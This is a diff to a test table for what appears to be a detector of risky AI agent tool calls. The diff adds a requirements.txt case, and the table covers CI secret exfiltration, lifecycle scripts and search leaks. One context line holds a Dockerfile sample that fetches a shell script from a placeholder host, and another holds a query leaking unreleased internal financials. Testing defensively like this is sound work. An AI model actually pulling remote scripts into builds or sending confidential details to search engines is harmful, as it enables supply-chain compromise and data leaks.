@@ -142,6 +142,7 @@ TOOL_CASES = [
     ({"file_path": ".github/workflows/ci.yml", "content": CI}, "Write", {"supply.ci_change", "supply.ci_secret_exfil"}, set()),
     ({"file_path": ".github/workflows/ci.yml", "content": CI_OK}, "Write", {"supply.ci_change"}, {"supply.ci_secret_exfil"}),
     ({"file_path": "package.json", "content": PKG}, "Write", {"supply.lifecycle_script"}, set()),
+    ({"file_path": "requirements.txt", "content": "flask[async]>=3.0\nrequests==2.31.0  # 钉版本的写法\n"}, "Write", {"supply.manifest_change"}, set()),
     ({"file_path": "app/utils.py", "content": GPL}, "Write", {"legal.license_marker"}, set()),
     ({"file_path": "Dockerfile", "content": "FROM node\nADD https://x.example/a.sh /tmp/a.sh"}, "Write", {"supply.dockerfile"}, set()),
     ({"query": "ACME 内部项目 Phoenix 未发布 财报"}, "WebSearch", {"privacy.search_leak"}, set()),
